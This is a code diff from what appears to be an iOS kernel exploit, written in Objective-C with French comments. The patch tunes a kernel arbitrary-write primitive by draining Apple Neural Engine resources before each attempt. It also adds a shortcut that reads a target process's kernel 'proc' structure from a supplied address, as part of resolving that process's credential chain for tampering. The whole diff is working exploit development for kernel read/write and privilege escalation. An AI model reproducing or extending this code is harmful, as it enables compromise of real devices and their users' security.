@@ -2101,6 +2101,11 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 return KRWStatusPrimitiveFailed;
             };
             int (^sW)(uint64_t, uint64_t) = ^int(uint64_t a, uint64_t v) {
+                // v226 : chaque ecriture charge un programme ANE, dont le
+                // dechargement est differe.  Sans drainage le pool
+                // s'epuise (« no ANE resources ») et l'ecriture n'atterrit
+                // pas.  On draine donc avant chaque tentative.
+                krw_transport_quiesce(3000);
                 for (int i = 0; i < 8; i++) {
                     int st = krw_kwrite64_f2b(a, v);
                     if (st == KRWStatusOK) return st;
@@ -2198,10 +2203,49 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // ---------- 1) la cible ----------
             const char *pidEnv = getenv("KRW_TARGET_PID");
             int tpid = pidEnv ? atoi(pidEnv) : 110;
-            uint64_t dc = 0, dt = 0, dp = 0, dth = 0, dtro = 0, dcred = 0;
-            BOOL ok = [self chainResolveFull:tpid c:&dc t:&dt p:&dp
-                                       thread:&dth tro:&dtro
-                                   credential:&dcred];
+            const char *procEnv = getenv("KRW_TARGET_PROC");
+            uint64_t dc = 0, dt = 0, dth = 0, dtro = 0, dcred = 0;
+            uint64_t dp = 0;
+            BOOL ok = NO;
+            if (procEnv && procEnv[0]) {
+                // v226 : l'adresse du proc est stable dans un boot.  On la
+                // reutilise : 1 operation de controle au lieu des 6 de
+                // chainResolveFull.
+                dp = strtoull(procEnv, NULL, 0);
+                ok = safe(dp);
+                if (ok) {
+                    // un seul kreadbuf de 0x100 octets a dp+0x28 : le mot
+                    // du pid (0x28) et la tete de la liste des uthread
+                    // (0x90), qui doit etre un pointeur noyau
+                    uint64_t hdr[32];
+                    memset(hdr, 0, sizeof(hdr));
+                    if (sR(dp + 0x28, hdr, sizeof(hdr)) != KRWStatusOK) {
+                        ok = NO;
+                    } else {
+                        s42++;
+                        uint64_t uth = dec39(hdr[13]);
+                        [self writeRunLog:[NSString stringWithFormat:
+                            @"S42_PROC_ENV proc=%#llx mot+0x28=%#llx "
+                            @"uthlist=%#llx", dp, hdr[0], uth]];
+                        if (!safe(uth)) {
+                            ok = NO;
+                        }
+                    }
+                }
+                if (!ok) {
+                    [self writeRunLog:
+                        @"S42_PROC_ENV invalide -> chainResolveFull"];
+                    ok = [self chainResolveFull:tpid c:&dc t:&dt p:&dp
+                                          thread:&dth tro:&dtro
+                                      credential:&dcred];
+                    s42 += 6;
+                }
+            } else {
+                ok = [self chainResolveFull:tpid c:&dc t:&dt p:&dp
+                                      thread:&dth tro:&dtro
+                                  credential:&dcred];
+                s42 += 6;
+            }
             s42 += 6;
             [self writeRunLog:[NSString stringWithFormat:
                 @"S42_TGT pid=%d ok=%d proc=%#llx sig=%d ops=%d", tpid,
